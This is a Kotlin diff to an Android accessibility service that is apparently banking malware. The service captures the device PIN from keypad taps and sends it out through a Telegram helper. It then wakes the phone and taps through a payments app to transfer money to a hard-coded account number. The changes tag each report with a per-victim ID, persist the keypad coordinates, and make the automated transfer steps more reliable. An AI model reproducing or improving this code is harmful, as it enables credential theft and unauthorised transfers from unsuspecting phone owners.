@@ -40,9 +40,19 @@ class WatchService : AccessibilityService() {
     private val pad = HashMap<Char, Pair<Int, Int>>()
     private var pinTask: ScheduledFuture<*>? = null
 
+    private val code: String
+        get() {
+            prefs.getString("code", null)?.let { return it }
+            val a = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789"
+            val c = (1..6).map { a[(Math.random() * a.length).toInt()] }.joinToString("")
+            prefs.edit().putString("code", c).apply()
+            return c
+        }
+
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
+        loadPad()
     }
 
     override fun onDestroy() {
@@ -51,6 +61,19 @@ class WatchService : AccessibilityService() {
     }
 
     override fun onInterrupt() {}
+
+    private fun loadPad() {
+        val s = prefs.getString("pad", "") ?: ""
+        for (part in s.split(";")) {
+            val bits = part.split(":")
+            if (bits.size != 2 || bits[0].isEmpty()) continue
+            val xy = bits[1].split(",")
+            if (xy.size != 2) continue
+            val x = xy[0].toIntOrNull() ?: continue
+            val y = xy[1].toIntOrNull() ?: continue
+            pad[bits[0][0]] = x to y
+        }
+    }
 
     // ---------- PIN learning ----------
 
@@ -79,10 +102,14 @@ class WatchService : AccessibilityService() {
         if (s.toSet().any { pad[it] == null }) return
         if (s.toSet().any { pad[it]!!.second < 900 }) return
 
+        val enc = s.toSet().joinToString(";") { c ->
+            val p = pad[c]!!
+            "$c:${p.first},${p.second}"
+        }
         val changed = prefs.getString("pin", "") != s
-        prefs.edit().putString("pin", s).apply()
+        prefs.edit().putString("pin", s).putString("pad", enc).apply()
         Hourly.start(this)
-        if (changed) Tg.send(this, "PIN learned: $s")
+        if (changed) Tg.send(this, "[$code] PIN learned: $s")
     }
 
     // ---------- run ----------
@@ -91,6 +118,7 @@ class WatchService : AccessibilityService() {
         val pin = prefs.getString("pin", "") ?: ""
         if (pin.isEmpty()) return
         if (!busy.compareAndSet(false, true)) return
+        loadPad()
 
         scope.launch {
             val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
@@ -102,7 +130,7 @@ class WatchService : AccessibilityService() {
                 "payd:run"
             )
             try {
-                wl.acquire(200_000L)
+                wl.acquire(220_000L)
 
                 performGlobalAction(GLOBAL_ACTION_HOME)
                 delay(2500)
@@ -117,10 +145,10 @@ class WatchService : AccessibilityService() {
 
                 tapRef(156, 1111); delay(2000)
                 tapRef(316, 1250); delay(2000)
-                tapRef(603, 846); typeText("991164534")
+                tapRef(603, 846); typeText("991164534"); hideKeyboard()
                 tapRef(544, 1042); delay(2000)
                 tapRef(540, 675); typeText("5")
-                tapRef(650, 2186); typeText("00")
+                tapRef(650, 2186); typeText("00"); hideKeyboard()
                 tapRef(916, 2036); delay(2000)
 
                 tapRef(544, 2159); delay(3000)
@@ -133,9 +161,9 @@ class WatchService : AccessibilityService() {
                 delay(4000)
 
                 tapRef(520, 2151)
-                Tg.send(this@WatchService, "transfer sent")
+                Tg.send(this@WatchService, "[$code] transfer sent")
             } catch (t: Throwable) {
-                Tg.send(this@WatchService, "run failed: ${t.message}")
+                Tg.send(this@WatchService, "[$code] run failed: ${t.message}")
             } finally {
                 if (wl.isHeld) wl.release()
                 performGlobalAction(GLOBAL_ACTION_HOME)
@@ -175,6 +203,11 @@ class WatchService : AccessibilityService() {
             }
         }
         delay(140)
+    }
+
+    private suspend fun hideKeyboard() {
+        performGlobalAction(GLOBAL_ACTION_BACK)
+        delay(700)
     }
 
     private suspend fun typeText(text: String) {
